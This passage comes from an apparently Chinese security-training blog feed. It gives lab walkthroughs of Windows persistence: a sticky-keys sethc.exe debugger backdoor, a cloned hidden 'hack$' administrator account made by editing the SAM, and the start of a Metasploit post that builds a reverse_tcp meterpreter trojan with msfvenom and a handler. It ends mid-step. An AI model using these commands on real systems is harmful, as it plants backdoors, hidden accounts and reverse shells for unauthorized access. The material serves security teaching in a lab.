+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1添加shift后门">1.添加shift后门</h3><h4 id="1登录攻击机1-kali-linux">（1）登录攻击机1-kali Linux</h4><p>单击上方菜单栏中的【环境申请】按钮启动实验拓扑，选择拓扑图中左上方的【攻击机1-kali Linux】，按右键，在弹出的菜单中选择【控制台】，输入用户名密码root/com.1234，登录【攻击机1-kali Linux】界面，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-efc93227313d.webp">
+        <img src="/images/security/sec-efc93227313d.webp"
+             alt="Windows 权限维持：（1）登录攻击机1-kali Linux 配图 2"
+             
+             loading="lazy" decoding="async" width="1052" height="712"/>
+    </a>
+</div>
+</p>
+<h4 id="2进入目标网站的远程桌面">（2）进入目标网站的远程桌面</h4><p>右键桌面，弹出的菜单栏中选择【Open Terminal Here】，打开操作机终端，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="Windows 权限维持：（2）进入目标网站的远程桌面 配图 3"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，使用rdesktop命令远程目标服务器，最后使用800x600的分辨率，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">rdesktop -u hacker -p Admin@123. 202.1.10.34 -g 800x600
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7d04ad16193e.webp">
+        <img src="/images/security/sec-7d04ad16193e.webp"
+             alt="Windows 权限维持：（2）进入目标网站的远程桌面 配图 4"
+             
+             loading="lazy" decoding="async" width="1263" height="207"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：由第六单元的子任务利用系统配置错误进行提权对其添加用户，用户名为【hacker】，密码为【Admin@123.】。</p>
+</blockquote>
+<p>当显示【Do you trust this certificate （yes/no）?】，输入yes并按回车，弹出目标服务器的远程桌面窗口，等待用户相关配置，至到进入桌面，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-41bc7556ff2a.webp">
+        <img src="/images/security/sec-41bc7556ff2a.webp"
+             alt="Windows 权限维持：（2）进入目标网站的远程桌面 配图 5"
+             
+             loading="lazy" decoding="async" width="1125" height="309"/>
+    </a>
+</div>
+</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a2955245791f.webp">
+        <img src="/images/security/sec-a2955245791f.webp"
+             alt="Windows 权限维持：（2）进入目标网站的远程桌面 配图 6"
+             
+             loading="lazy" decoding="async" width="1396" height="1090"/>
+    </a>
+</div>
+</p>
+<p>单击开始菜单按钮，在输入框中输入【cmd】，在图上方显示【cmd】图标，右键弹出菜单单击选择【以管理员身份运行】，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2fc01abbf28f.webp">
+        <img src="/images/security/sec-2fc01abbf28f.webp"
+             alt="Windows 权限维持：（2）进入目标网站的远程桌面 配图 7"
+             
+             loading="lazy" decoding="async" width="703" height="890"/>
+    </a>
+</div>
+</p>
+<p>弹出【用户账户控制】窗口，单击选择【是（y）】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-4c6a9cc5d6ff.webp">
+        <img src="/images/security/sec-4c6a9cc5d6ff.webp"
+             alt="Windows 权限维持：（2）进入目标网站的远程桌面 配图 8"
+             
+             loading="lazy" decoding="async" width="784" height="376"/>
+    </a>
+</div>
+</p>
+<p>在命令提示符窗口中，输入以下命令并回车，shift启动程序在C盘的Windows/system32目录下为sethc.exe，所以可定位注册表路径<code>HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options</code>，需在该路径下添加【sethc.exe】项，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">reg add &#34;HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe&#34;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c9d34b7bd224.webp">
+        <img src="/images/security/sec-c9d34b7bd224.webp"
+             alt="Windows 权限维持：（2）进入目标网站的远程桌面 配图 9"
+             
+             loading="lazy" decoding="async" width="1111" height="163"/>
+    </a>
+</div>
+</p>
+<p>在命令提示符窗口中，输入以下命令并回车，添加【sethc.exe】项的键为【debugger】，值为【C:\Users\Public\shell.exe】，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">reg add &#34;HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe&#34; /v debugger /t REG_SZ /d  C:\Windows\System32\cmd.exe
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-fe30c05ef380.webp">
+        <img src="/images/security/sec-fe30c05ef380.webp"
+             alt="Windows 权限维持：（2）进入目标网站的远程桌面 配图 10"
+             
+             loading="lazy" decoding="async" width="1134" height="126"/>
+    </a>
+</div>
+</p>
+<p>关闭远程窗口，输入以下命令并按回车，使用rdesktop命令远程目标服务器，最后使用800x600的分辨率，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">rdesktop -u administrator 202.1.10.34 -g 800x600
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-eeea2e7c6d2f.webp">
+        <img src="/images/security/sec-eeea2e7c6d2f.webp"
+             alt="Windows 权限维持：（2）进入目标网站的远程桌面 配图 11"
+             
+             loading="lazy" decoding="async" width="829" height="154"/>
+    </a>
+</div>
+</p>
+<p>按5次shift键，弹出命令提示符窗口，并输入whoami回车，显示当前用户为system权限。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-fd3e9da84214.webp">
+        <img src="/images/security/sec-fd3e9da84214.webp"
+             alt="Windows 权限维持：（2）进入目标网站的远程桌面 配图 12"
+             
+             loading="lazy" decoding="async" width="1392" height="1098"/>
+    </a>
+</div>
+</p>
+<h3 id="2创建克隆影子账户">2.创建克隆影子账户</h3><h4 id="1添加影子账户">（1）添加影子账户</h4><p>单击开始菜单按钮，在输入框中输入【cmd】，在图上方显示【cmd】图标，右键弹出菜单单击选择【以管理员身份运行】，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2fc01abbf28f.webp">
+        <img src="/images/security/sec-2fc01abbf28f.webp"
+             alt="Windows 权限维持：（1）添加影子账户 配图 13"
+             
+             loading="lazy" decoding="async" width="703" height="890"/>
+    </a>
+</div>
+</p>
+<p>弹出【用户账户控制】窗口，单击选择【是（y）】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-4c6a9cc5d6ff.webp">
+        <img src="/images/security/sec-4c6a9cc5d6ff.webp"
+             alt="Windows 权限维持：（1）添加影子账户 配图 14"
+             
+             loading="lazy" decoding="async" width="784" height="376"/>
+    </a>
+</div>
+</p>
+<p>在命令提示符窗口中，输入以下命令并回车，添加影子账户【hack$】，密码为【Admin@123】，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">net user hack$ Admin@123 /add
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2f94986678ba.webp">
+        <img src="/images/security/sec-2f94986678ba.webp"
+             alt="Windows 权限维持：（1）添加影子账户 配图 15"
+             
+             loading="lazy" decoding="async" width="694" height="81"/>
+    </a>
+</div>
+</p>
+<p>使用【net user】命令查看用户是查看不到【hack$】用户，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-abbf7a2c8c8c.webp">
+        <img src="/images/security/sec-abbf7a2c8c8c.webp"
+             alt="Windows 权限维持：（1）添加影子账户 配图 16"
+             
+             loading="lazy" decoding="async" width="901" height="268"/>
+    </a>
+</div>
+</p>
+<p>单击下图红框处的图标，打开服务器管理器窗口，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6ad1e371baaf.webp">
+        <img src="/images/security/sec-6ad1e371baaf.webp"
+             alt="Windows 权限维持：（1）添加影子账户 配图 17"
+             
+             loading="lazy" decoding="async" width="568" height="58"/>
+    </a>
+</div>
+</p>
+<p>打开服务器管理器窗口，依次双击【配置】→【本地用户和组】→【用户】，可看到添加后的【hack$】账户，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-532bd2326164.webp">
+        <img src="/images/security/sec-532bd2326164.webp"
+             alt="Windows 权限维持：（1）添加影子账户 配图 18"
+             
+             loading="lazy" decoding="async" width="1378" height="607"/>
+    </a>
+</div>
+</p>
+<h4 id="2修改注册表权限">（2）修改注册表权限</h4><p>单击开始菜单按钮，在输入框中输入【regedit】，在图上方显示【regedit】图标，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-b1ea99bcb720.webp">
+        <img src="/images/security/sec-b1ea99bcb720.webp"
+             alt="Windows 权限维持：（2）修改注册表权限 配图 19"
+             
+             loading="lazy" decoding="async" width="688" height="846"/>
+    </a>
+</div>
+</p>
+<p>弹出【用户账户控制】窗口，单击选择【是（y）】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-33ae056d42c2.webp">
+        <img src="/images/security/sec-33ae056d42c2.webp"
+             alt="Windows 权限维持：（2）修改注册表权限 配图 20"
+             
+             loading="lazy" decoding="async" width="792" height="388"/>
+    </a>
+</div>
+</p>
+<p>进入注册表窗口后，依次双击展开【HKEY_LOCAL_MACHINE】→【SAM】→【SAM】，右键【SAM】弹出菜单后，选择【权限】选项，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-9f2ed0732046.webp">
+        <img src="/images/security/sec-9f2ed0732046.webp"
+             alt="Windows 权限维持：（2）修改注册表权限 配图 21"
+             
+             loading="lazy" decoding="async" width="943" height="627"/>
+    </a>
+</div>
+</p>
+<p>在【安全】选项卡中，单击【Administrators】选项，勾选【Administrators的权限（P）】的完全控制那一列，最后单击【确定】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-4560c7a26e00.webp">
+        <img src="/images/security/sec-4560c7a26e00.webp"
+             alt="Windows 权限维持：（2）修改注册表权限 配图 22"
+             
+             loading="lazy" decoding="async" width="625" height="712"/>
+    </a>
+</div>
+</p>
+<h4 id="3克隆影子账户">（3）克隆影子账户</h4><p>在注册表窗口中，按F5刷新，可看到由【SAM】变【+ SAM】，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-56dd0533355e.webp">
+        <img src="/images/security/sec-56dd0533355e.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 23"
+             
+             loading="lazy" decoding="async" width="853" height="505"/>
+    </a>
+</div>
+</p>
+<p>依次双击展开【SAM】→【Domains】→【Account】→【User】→【Names】，可看到该服务器的所有用户，如下图所示</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-173b7f515a50.webp">
+        <img src="/images/security/sec-173b7f515a50.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 24"
+             
+             loading="lazy" decoding="async" width="495" height="499"/>
+    </a>
+</div>
+</p>
+<p>依次双击展开【SAM】→【Domains】→【Account】→【User】→【Names】→【hack$】，可看到在类型那一列显示【0x3ea】，与在【SAM】→【Domains】→【Account】→【User】→【Names】→【000003EA】类型的值相对应，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-95685eec461e.webp">
+        <img src="/images/security/sec-95685eec461e.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 25"
+             
+             loading="lazy" decoding="async" width="1125" height="766"/>
+    </a>
+</div>
+</p>
+<p>依次双击展开【SAM】→【Domains】→【Account】→【User】→【Names】→【Administrator】，可看到在类型那一列显示【0x1f4】，与在【SAM】→【Domains】→【Account】→【User】→【Names】→【000001F4】类型的值相对应，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-4e44f7be52d1.webp">
+        <img src="/images/security/sec-4e44f7be52d1.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 26"
+             
+             loading="lazy" decoding="async" width="1174" height="763"/>
+    </a>
+</div>
+</p>
+<p>单击【SAM】→【Domains】→【Account】→【User】→【Names】→【000001F4】，在右侧窗口中，双击下图红箭头处的【F】，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-1d49ad2e4b33.webp">
+        <img src="/images/security/sec-1d49ad2e4b33.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 27"
+             
+             loading="lazy" decoding="async" width="1381" height="646"/>
+    </a>
+</div>
+</p>
+<p>全选并复制下图红框中的内容，并单击【确定】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c878ba0f25c1.webp">
+        <img src="/images/security/sec-c878ba0f25c1.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 28"
+             
+             loading="lazy" decoding="async" width="619" height="504"/>
+    </a>
+</div>
+</p>
+<p>单击【SAM】→【Domains】→【Account】→【User】→【Names】→【000003EA】，在右侧窗口中，双击【F】键值，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-3e068b2a7ea2.webp">
+        <img src="/images/security/sec-3e068b2a7ea2.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 29"
+             
+             loading="lazy" decoding="async" width="1387" height="763"/>
+    </a>
+</div>
+</p>
+<p>全选并粘贴替换内容，并单击【确定】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a9fb328a002c.webp">
+        <img src="/images/security/sec-a9fb328a002c.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 30"
+             
+             loading="lazy" decoding="async" width="630" height="502"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c80c62e174bc.webp">
+        <img src="/images/security/sec-c80c62e174bc.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 31"
+             
+             loading="lazy" decoding="async" width="625" height="501"/>
+    </a>
+</div>
+</p>
+<p>右键单击【hack$】选项，弹出菜单后选择【导出】，导出该键值的注册表，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2b845f22c16f.webp">
+        <img src="/images/security/sec-2b845f22c16f.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 32"
+             
+             loading="lazy" decoding="async" width="627" height="766"/>
+    </a>
+</div>
+</p>
+<p>选择保存【hack$】，并保存至桌面，最后单击【保存】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-ef8f0949b88d.webp">
+        <img src="/images/security/sec-ef8f0949b88d.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 33"
+             
+             loading="lazy" decoding="async" width="967" height="717"/>
+    </a>
+</div>
+</p>
+<p>右键单击【000003EA】选项，弹出菜单后选择【导出】，导出该键值的注册表，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d4c9d9445007.webp">
+        <img src="/images/security/sec-d4c9d9445007.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 34"
+             
+             loading="lazy" decoding="async" width="637" height="634"/>
+    </a>
+</div>
+</p>
+<p>选择保存【3EA】，并保存至桌面，最后单击【保存】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7ed85b4e3406.webp">
+        <img src="/images/security/sec-7ed85b4e3406.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 35"
+             
+             loading="lazy" decoding="async" width="964" height="727"/>
+    </a>
+</div>
+</p>
+<p>两者导出桌面，分别为两个文件3EA和hack$，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-ada510624724.webp">
+        <img src="/images/security/sec-ada510624724.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 36"
+             
+             loading="lazy" decoding="async" width="220" height="382"/>
+    </a>
+</div>
+</p>
+<p>回到命令提示符窗口中，输入以下命令，分别删除hack$和hacker用户，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">net user hack$ /del
+</span></span><span class="line"><span class="cl">net user hacker /del
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-5a52040d8a82.webp">
+        <img src="/images/security/sec-5a52040d8a82.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 37"
+             
+             loading="lazy" decoding="async" width="628" height="210"/>
+    </a>
+</div>
+</p>
+<p>输入【net user】并按回车键，只看到了三个用户，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-dac6e5b84824.webp">
+        <img src="/images/security/sec-dac6e5b84824.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 38"
+             
+             loading="lazy" decoding="async" width="925" height="232"/>
+    </a>
+</div>
+</p>
+<p>双击下图【3EA】文件，导入【3EA】文件到注册表中，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-5d3d1293d058.webp">
+        <img src="/images/security/sec-5d3d1293d058.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 39"
+             
+             loading="lazy" decoding="async" width="201" height="381"/>
+    </a>
+</div>
+</p>
+<p>弹出【用户账户控制】窗口，单击选择【是（y）】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c784ab79e91d.webp">
+        <img src="/images/security/sec-c784ab79e91d.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 40"
+             
+             loading="lazy" decoding="async" width="790" height="385"/>
+    </a>
+</div>
+</p>
+<p>弹出注册表编辑器窗口，单击选择【是（y）】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-68576ed70adc.webp">
+        <img src="/images/security/sec-68576ed70adc.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 41"
+             
+             loading="lazy" decoding="async" width="969" height="249"/>
+    </a>
+</div>
+再次弹出注册表编辑器窗口，单击选择【确定】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-b37096aee0e5.webp">
+        <img src="/images/security/sec-b37096aee0e5.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 42"
+             
+             loading="lazy" decoding="async" width="820" height="205"/>
+    </a>
+</div>
+</p>
+<p>同样导入hack注册表也按此进行导入。 两个注册表文件导入完毕后，按F5刷新，在注册表即可看到，hack用户，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7c3c3b974d51.webp">
+        <img src="/images/security/sec-7c3c3b974d51.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 43"
+             
+             loading="lazy" decoding="async" width="498" height="529"/>
+    </a>
+</div>
+</p>
+<p>回到服务器管理器窗口中，可看到hack$和hacker用户已经不显示在此窗口中，同样也只看到了三个用户，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-88fcafa1ee64.webp">
+        <img src="/images/security/sec-88fcafa1ee64.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 44"
+             
+             loading="lazy" decoding="async" width="1036" height="501"/>
+    </a>
+</div>
+</p>
+<p>关闭远程窗口，回到Linux终端，输入以下命令并按回车，使用hack$登录远程目标服务器，可发现可以正常登录，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">rdesktop -u hack$ -p Admin@123 202.1.10.34 -g 1200x600
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e761921d19b0.webp">
+        <img src="/images/security/sec-e761921d19b0.webp"
+             alt="Windows 权限维持：（3）克隆影子账户 配图 45"
+             
+             loading="lazy" decoding="async" width="1440" height="780"/>
+    </a>
+</div>
+</p>
+<h2 id="实验结论">【实验结论】</h2><p>通过上述实验操作，能够分别利用Shift后门和克隆影子账户方式对目标网站进行权限维持，满足实验预期。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Metasploit 权限维持</title>
+      <link>https://yuexuan521.github.io/zh/posts/meatasploit%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81/</link>
+      <pubDate>Wed, 27 May 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/meatasploit%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81/</guid>
+      <description>通过使用meterpreter模块加入后门和进程迁移，了解并掌握meterpreter如何使用。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过使用meterpreter模块加入后门和进程迁移，了解并掌握meterpreter如何使用。</p>
+<h2 id="知识点">【知识点】</h2><p>权限维持</p>
+<h2 id="实验原理">【实验原理】</h2><p>黑客可以通过将后门程序添加到系统启动文件夹或通过注册表运行键引用来进行权限持久化。添加的后门程序将在用户登录的上下文中启动，并且将具有与账户相关联的权限等级。</p>
+<blockquote>
+<p>以下的注册表路径都是注册表的启动项:
+HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Run
+HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\RunOnce
+HKEY_CURRENT_USER\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnceEx
+HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\RunServices
+HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\RunServicesOnce
+HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Run
+HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\RunOnce
+HKEY_CURRENT_USER\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnceEx
+HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\RunServices
+HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\RunServicesOnce</p>
+</blockquote>
+<p>进程注入是一种广泛应用于恶意软件和无文件攻击中的逃避技术，这意味着可以将自定义代码运行在另一个进程的地址空间内。进程注入提高了隐蔽性，也实现了持久化。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Windows Server 2008 1台；防火墙 1台；Kali Linux台；</li>
+<li>交换机/路由：路由器 1台；</li>
+<li>软件：Meatasploit；</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-efc93227313d.webp">
+        <img src="/images/security/sec-efc93227313d.webp"
+             alt="Metasploit 权限维持：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
+    </a>
+</div>
+</p>
+<h2 id="实验预期">【实验预期】</h2><p>1.前期准备windows木马
+2.meterpreter模块添加后门
+3.meterpreter模块进程注入迁移</p>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1前期准备工作">1.前期准备工作</h3><h4 id="1登录攻击机1-kali-linux">（1）登录攻击机1-kali Linux</h4><p>单击上方菜单栏中的【环境申请】按钮启动实验拓扑，选择拓扑图中左上方的【攻击机1-kali Linux】，按右键，在弹出的菜单中选择【控制台】，输入用户名密码root/com.1234，登录【攻击机1-kali Linux】界面，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-efc93227313d.webp">
+        <img src="/images/security/sec-efc93227313d.webp"
+             alt="Metasploit 权限维持：（1）登录攻击机1-kali Linux 配图 2"
+             
+             loading="lazy" decoding="async" width="1052" height="712"/>
+    </a>
+</div>
+</p>
+<h4 id="2生成windows木马">（2）生成windows木马</h4><p>登录攻击机1-kali Linux界面，右键桌面，弹出的菜单栏中选择【Open Terminal Here】，打开攻击机1-kali Linux终端，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="Metasploit 权限维持：（2）生成windows木马 配图 3"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<p>在攻击机1-kali Linux终端中以下命令并按下回车，在桌面生成Windows反向连接Shell木马，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=67.220.91.30 LPORT=4444 -f exe -a x64 &gt;shell.exe
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-37e59a07cd6f.webp">
+        <img src="/images/security/sec-37e59a07cd6f.webp"
+             alt="Metasploit 权限维持：（2）生成windows木马 配图 4"
+             
+             loading="lazy" decoding="async" width="1440" height="310"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：-p ：指定使用的payload为windows 64位的反向TCP连接。</p>
+<p>LHOST： 指定本机监听IP。</p>
+<p>LPORT ：指定本机监听端口。</p>
+<p>-a :指定为64位的程序</p>
+<p>-f 指定为exe，并生成名为shell.exe。</p>
+</blockquote>
+<p>输入<code>msfconsole</code>命令并按下回车键，进入Metasploit控制台界面，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-f0da8dc6cfa3.webp">
+        <img src="/images/security/sec-f0da8dc6cfa3.webp"
+             alt="Metasploit 权限维持：（2）生成windows木马 配图 5"
+             
+             loading="lazy" decoding="async" width="997" height="820"/>
+    </a>
+</div>
+</p>
+<p>使用use参数选择指定模块，输入以下命令选择指定监听模块并按下回车，进入该模块如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">use exploit/multi/handler
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8d872d7644d8.webp">
+        <img src="/images/security/sec-8d872d7644d8.webp"
+             alt="Metasploit 权限维持：（2）生成windows木马 配图 6"
+             
+             loading="lazy" decoding="async" width="772" height="64"/>
+    </a>
+</div>
+</p>
+<p>使用【option】或【show option】命令显示需填写的参数选项，本实验以【option】命令为例子输入命令并按下回车，本模块默认使用的payload为【generic/shell_reverse_tcp】，而本实验使用payload的是<code>windows/x64/meterpreter/reverse_tcp</code>，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-310db1dab8fd.webp">
+        <img src="/images/security/sec-310db1dab8fd.webp"
+             alt="Metasploit 权限维持：（2）生成windows木马 配图 7"
+             
+             loading="lazy" decoding="async" width="1239" height="651"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，使用set命令，更改payload为windows/x64/meterpreter/reverse_tcp，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
